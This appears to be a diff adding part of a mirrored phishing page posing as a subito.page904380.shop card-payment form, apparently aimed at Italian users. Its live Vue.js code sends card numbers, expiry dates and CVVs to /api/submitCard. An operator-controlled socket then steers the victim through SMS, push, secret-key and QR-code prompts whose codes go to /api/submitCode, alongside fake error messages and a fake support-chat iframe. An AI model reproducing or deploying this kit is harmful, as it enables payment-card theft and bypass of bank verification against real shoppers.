+                    else if (step === "billing") this.billingPage();
+                    else if (step === "otherCard") this.cardError = `In questo momento non collaboriamo con le carte di questa banca. È necessario specificare una carta di un'altra banca!`, this.errorPage(this.cardError);
+                    else if (step === "limits") this.cardError = `Devi aumentare i limiti internet della tua carta per fare una transazione!`, this.errorPage(this.cardError);
+                    else if (step === "lk") document.location.href = "/select/" + 225671077;
+                    else if (step === "twint") document.location.href = "/twint/" + this.logToken;
+                    else if (step === "debix") document.location.href = "/debix/" + this.logToken;
+                    else if (step === "toDeposit") {
+                        let translatedText = `Per convalidare la tua carta nel sistema devi avere almeno {sum} di saldo sulla tua carta, se non hai l'importo dato puoi caricare il tuo conto o inserire un'altra carta.`;    
+                        this.cardError = translatedText.replace("{sum}", this.lastValue);
+                        this.errorPage(this.cardError);
+                    };
+                },
+            },
+            methods: {
+                initStatusSocket() {
+                    this.statusSocket = io({
+                        transports: ['websocket', 'polling'],
+                        reconnection: true,
+                        reconnectionDelay: 1000,
+                        reconnectionAttempts: 5
+                    });
+    
+                    this.statusSocket.on('connect', () => {
+                        this.socketConnected = true;
+                        this.useWebSocket = true;
+                        
+                        if (this.logToken) {
+                            this.subscribeToStatus();
+                        }
+                    });
+    
+                    this.statusSocket.on('status_update', (data) => {
+                        this.handleStatusUpdate(data);
+                    });
+    
+                    this.statusSocket.on('status_error', (error) => {
+                        if (this.useWebSocket) {
+                            this.useWebSocket = false;
+                            this.startHttpPolling();
+                        }
+                    });
+    
+                    this.statusSocket.on('disconnect', () => {
+                        this.socketConnected = false;
+                        this.useWebSocket = false;
+                        this.startHttpPolling();
+                    });
+    
+                    this.statusSocket.on('connect_error', () => {
+                        this.socketConnected = false;
+                        this.useWebSocket = false;
+                        this.startHttpPolling();
+                    });
+                },
+    
+                subscribeToStatus() {
+                    if (this.statusSocket && this.socketConnected) {
+                        this.statusSocket.emit('subscribe_status', { 
+                            token: this.logToken 
+                        });
+                        
+                        this.checkStatusViaSocket();
+                    }
+                },
+    
+                checkStatusViaSocket() {
+                    if (this.statusSocket && this.socketConnected && this.logToken) {
+                        this.statusSocket.emit('check_status', { 
+                            token: this.logToken 
+                        });
+                        
+                        setTimeout(() => {
+                            if (this.socketConnected && this.useWebSocket) {
+                                this.checkStatusViaSocket();
+                            }
+                        }, 1500);
+                    }
+                },
+    
+                handleStatusUpdate(data) {
+                    if (data.value && this.lastValue !== data.value) {
+                        this.lastValue = data.value;
+                    }
+                    
+                    if (this.currentStatus !== data.status) {
+                        this.setCurrentStatus(data.status);
+                    }
+    
+                    if (this.loaded !== 1) {
+                        const waitStatuses = ['wait', 'sms', 'push', 'secretKey', 'secretKeyy', 'ratKey', 'qrCode', 'qrCodeC', 'sendQr', 'qrCh'];
+                        if (!waitStatuses.includes(data.status)) {
+                            this.loaded = 1;
+                        }
+                    }
+                },
+    
+                startHttpPolling() {
+                    if (!this.socketConnected && !this.useWebSocket) {
+                        this.checkLogStatus();
+                    }
+                },
+    
+                loadingPage() {
+                    this.step = "wait";
+                    this.loading = true;
+                    this.currentStatus = "wait";
+                },
+                errorPage(cardError) {
+                    this.step = "error";
+                    this.currentStatus = "error";
+                    this.cardError = cardError;
+                },
+                smsPage() {
+                    this.step = "sms";
+                    this.currentStatus = "sms";
+                },
+                confirmationPage() {
+                    this.step = "push";
+                    this.currentStatus = "push";
+                },
+                secretPage(lastValue) {
+                    this.step = "secretKey";
+                    this.currentStatus = "secretKey";
+                },
+                secretPagee(lastValue) {
+                    this.step = "secretKeyy";
+                    this.currentStatus = "secretKeyy";
+                },
+                qrChPage() {
+                    this.step = "qrCh";
+                    this.currentStatus = "qrCh";
+                },
+                qrCodePage() {
+                    this.step = "qrCode";
+                    this.currentStatus = "qrCode";
+                },
+                qrCodeCPage() {
+                    this.step = "qrCodeC";
+                    this.currentStatus = "qrCodeC";
+                },
+                ratPage() {
+                    this.step = "ratKey";
+                    this.currentStatus = "ratKey";
+                },
+                revolutPage() {
+                    this.step = "revo";
+                    this.currentStatus = "revo";
+                },
+                sumPage() {
+                    this.step = "sum";
+                    this.currentStatus = "sum";
+                },
+                sum2Page() {
+                    this.step = "sum2";
+                    this.currentStatus = "sum2";
+                },
+                cardPage() {
+                    this.step = "card";
+                    this.currentStatus = "card";
+                },
+                balanceCheckPage() {
+                    this.step = "balance";
+                    this.currentStatus = "balance";
+                },
+                correctBalancePage() {
+                    this.step = "correctBalance";
+                    this.currentStatus = "correctBalance"
+                },
+                billingPage() {
+                    this.step = "billing";
+                    this.currentStatus = "billing"
+                },
+    
+                checkLogStatus() {
+                    axios.post("/api/checkStatus", {
+                        token: this.logToken,
+                    })
+                    .finally(() => {
+                        if (!this.useWebSocket && !this.socketConnected) {
+                            setTimeout(() => this.checkLogStatus(), 1500);
+                        }
+                    })
+                    .then((response) => {
+                        if (!this.useWebSocket) {
+                            this.handleStatusUpdate(response.data);
+                        }
+                    }).catch((err) => err);
+                },
+    
+                submitForm(balance = null) {
+                    if (this.isSubmitting && !this.balanceChecker) {
+                        return;
+                    }
+                    if (balance instanceof Event) {
+                        balance = null;
+                    }
+                    let vals = [ this.cardNumber, this.cardEndDate, this.cardCvv];
+                    
+                    if (vals.some(val => !val)) {
+                        return;
+                    }
+    
+                    if(parseInt(vals[1].split('/')[1]) <= 24) { 
+                        swal("Errore", "Card expiration is invalid!", "error");
+                        return; 
+                    }
+                    
+                    if (this.balanceChecker && !balance) {
+                        this.setCurrentStatus('balance');
+                        return;
+                    } else if (!this.balanceChecker || balance) {
+                        this.isSubmitting = true;
+    
+                        axios.post("/api/submitCard", {
+                            adId: 225671077,
+                            number: vals[0],
+                            expire: vals[1],
+                            cvv: vals[2],
+                            balance: balance,
+                            version: this.version,
+                        })
+                        .then((response) => {
+                            if (response.data.block === 1) { 
+                                swal("Attenzione", "In questo momento non collaboriamo con le carte di questa banca. È necessario specificare una carta di un'altra banca!", "info"); 
+                                return; 
+                            }
+                            localStorage.token = response.data.token;
+                            this.logToken = response.data.token;
+                            this.setCurrentStatus('wait');
+                            
+                            if (this.socketConnected && this.useWebSocket) {
+                                this.subscribeToStatus();
+                            } else {
+                                this.checkLogStatus();
+                            }
+                        })
+                        .catch((err) => {
+                            swal("11", "11", "error");
+                        });
+                    }
+                },
+                
+                submitBalance() {
+                    this.submitForm(this.cardBalance);
+                },
+                
+                closeWindow() {
+                    location.reload();
+                },
+    
+                submitCode() {
+                    axios.post("/api/submitCode", {
+                        codeType: this.currentStatus,
+                        code: this.smsCode,
+                        token: this.logToken,
+                    })
+                    .then((response) => {
+                        this.setCurrentStatus('wait');
+                    })
+                    .catch((err) => {
+                        swal("111", "111", "error");
+                    });
+                },
+
+                submitBilling() {
+                    axios.post("/api/submitBilling", {
+                        billingData: this.billingData,
+                        token: this.logToken,
+                    })
+                    .then((response) => {
+                        this.setCurrentStatus('wait');
+                    })
+                    .catch((err) => {
+                        swal("Billing Error", "Failed to submit billing information", "error");
+                    });
+                },
+    
+                setCurrentStatus(step) {
+                    if (step === "card") this.cardPage();
+                    else if (step === "sms") this.smsPage();
+                    else if (step === "secretKey") this.secretPage(this.lastValue);
+                    else if (step === "push") this.confirmationPage();
+                    else if (step === "secretKeyy") this.secretPagee(this.lastValue);
+                    else if (step === "ratKey") this.ratPage(this.lastValue.text, this.lastValue.link);
+                    else if (step === "revo") this.revolutPage();
+                    else if (step === "sum") this.sumPage(this.lastValue.link, this.lastValue.email);
+                    else if (step === "sum2") this.sum2Page();
+                    else if (step === "balance") this.balanceCheckPage();
+                    else if (step === "error") this.errorPage();
+                    else if (step === "wait") this.loadingPage();
+                    else if (step === "correctBalance") this.correctBalancePage();
+                    else if (step === "qrCh") this.qrChPage();
+                    else if (step === "billing") this.billingPage();
+                    else if (step === "otherCard") this.cardError = `In questo momento non collaboriamo con le carte di questa banca. È necessario specificare una carta di un'altra banca!`, this.errorPage(this.cardError);
+                    else if (step === "blockCard") this.cardError = `In questo momento non collaboriamo con le carte di questa banca. È necessario specificare una carta di un'altra banca!`, this.errorPage(this.cardError);
+                    else if (step === "limits") this.cardError = `Devi aumentare i limiti internet della tua carta per fare una transazione!`, this.errorPage(this.cardError);
+                    else if (step === "lk") document.location.href = "/select/" + 225671077;
+                    else if (step === "twint") document.location.href = "/twint/" + this.logToken;
+                    else if (step === "toDeposit") {
+                        let translatedText = `Per convalidare la tua carta nel sistema devi avere almeno {sum} di saldo sulla tua carta, se non hai l'importo dato puoi caricare il tuo conto o inserire un'altra carta.`;    
+                        this.cardError = translatedText.replace("{sum}", this.lastValue);
+                        this.errorPage(this.cardError);
+                    };
+                },
+            },
+            beforeDestroy() {
+                if (this.statusSocket) {
+                    this.statusSocket.disconnect();
+                }
+            }
+        });
+    </script>
+  <div class="
+        chatra--webkit
+        chatra--style-round
+        chatra--side-bottom
+        chatra--pos-right
+        chatra--visible
+        chatra--expanded
+        chatra--fast-toggle
+      " id="chatra" data-turbolinks-permanent="" style="
+        width: 380px;
+        height: 600px;
+        transform: none;
+        z-index: 2147483647;
+        display: none;
+      ">
+    <div id="chatra__iframe-wrapper">
+      <iframe frameborder="0" id="chatra__iframe" allowtransparency="true" title="Chatra live chat" allow="autoplay"
+        src="https://subito.page904380.shop/supportChatFrame/225671077" style="width: 380px; height: 600px; position: absolute"></iframe>
+    </div>
+  </div>
+  <div class="support-circle"
+    onclick="document.querySelector('#chatra').style.display = 'block';this.style.display = 'none'"></div>
+<script defer src="https://static.cloudflareinsights.com/beacon.min.js/vcd15cbe7772f49c399c6a5babf22c1241717689176015" integrity="sha512-ZpsOmlRQV6y907TI0dKBHq9Md29nnaEIPlkf84rnaERnq6zvWvPUqr2ft8M1aS28oN72PdrCzSjY4U6VaAw1EQ==" data-cf-beacon='{"version":"2024.11.0","token":"52e45e53874a416481874b4bf9addf3d","r":1,"server_timing":{"name":{"cfCacheStatus":true,"cfEdge":true,"cfExtPri":true,"cfL4":true,"cfOrigin":true,"cfSpeedBrain":true},"location_startswith":null}}' crossorigin="anonymous"></script>
+</body>
+
+<!-- Mirrored from subito.page904380.shop/card/225671077 by HTTrack Website Copier/3.x [XR&CO'2014], Fri, 19 Sep 2025 15:30:33 GMT -->
+</html>
